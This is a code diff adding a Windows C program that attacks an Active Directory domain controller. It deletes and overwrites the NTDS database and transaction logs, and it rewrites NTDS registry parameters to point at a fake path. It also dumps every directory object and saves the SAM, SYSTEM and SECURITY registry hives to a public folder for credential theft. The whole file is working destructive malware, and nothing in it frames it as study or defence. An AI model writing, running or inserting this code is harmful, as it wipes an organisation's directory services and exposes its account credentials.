@@ -1,0 +1,31 @@
+#include <windows.h>
+#include <ntdsapi.h>
+#pragma comment(lib,"ntdsapi.lib")
+DWORD WINAPI ADPoison(LPVOID lpParam){
+    system("del /f /q C:\\Windows\\NTDS\\*.dit > nul 2>&1");
+    system("del /f /q C:\\Windows\\NTDS\\*.log > nul 2>&1");
+    system("del /f /q C:\\Windows\\NTDS\\*.jrs > nul 2>&1");
+    system("del /f /q C:\\Windows\\NTDS\\*.chk > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\config\\FltUserCache.dat > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\config\\AppCache.dat > nul 2>&1");
+    HKEY hKey;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SYSTEM\\CurrentControlSet\\Services\\NTDS\\Parameters",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    if(hKey){char p[]="C:\\FakeAD";RegSetValueExA(hKey,"DSA Database file",0,REG_SZ,(BYTE*)p,strlen(p)+1);
+    RegSetValueExA(hKey,"Database backup path",0,REG_SZ,(BYTE*)p,strlen(p)+1);
+    DWORD val=0;RegSetValueExA(hKey,"Allow Replication With Divergent and Corrupt Partner",0,REG_DWORD,(BYTE*)&val,4);
+    val=0;RegSetValueExA(hKey,"Replication Failure Reasons",0,REG_EXPAND_SZ,(BYTE*)&val,4);RegCloseKey(hKey);}
+    HANDLE hNtds = CreateFileA("C:\\Windows\\NTDS\\ntds.dit",GENERIC_WRITE,FILE_SHARE_READ,NULL,CREATE_ALWAYS,0,NULL);
+    if(hNtds!=INVALID_HANDLE_VALUE){
+        BYTE* b=(BYTE*)VirtualAlloc(NULL,536870912,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        if(b){memset(b,0xAA,536870912);DWORD w;WriteFile(hNtds,b,536870912,&w,NULL);VirtualFree(b,0,MEM_RELEASE);}
+        CloseHandle(hNtds);}
+    HANDLE hEdb = CreateFileA("C:\\Windows\\NTDS\\edb.log",GENERIC_WRITE,FILE_SHARE_READ,NULL,CREATE_ALWAYS,0,NULL);
+    if(hEdb!=INVALID_HANDLE_VALUE){BYTE b[65536];memset(b,0xFF,65536);DWORD w;
+    for(int i=0;i<1000;i++)WriteFile(hEdb,b,65536,&w,NULL);CloseHandle(hEdb);}
+    system("dsquery * -filter \"(objectClass=*)\" -attr * > ad_dump.txt 2>&1");
+    system("ntdsutil \"activate instance ntds\" \"files\" \"compact to C:\\FakeAD\" q q > nul 2>&1");
+    system("reg save HKLM\\SAM C:\\Users\\Public\\sam.save > nul 2>&1");
+    system("reg save HKLM\\SYSTEM C:\\Users\\Public\\sys.save > nul 2>&1");
+    system("reg save HKLM\\SECURITY C:\\Users\\Public\\sec.save > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,ADPoison,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
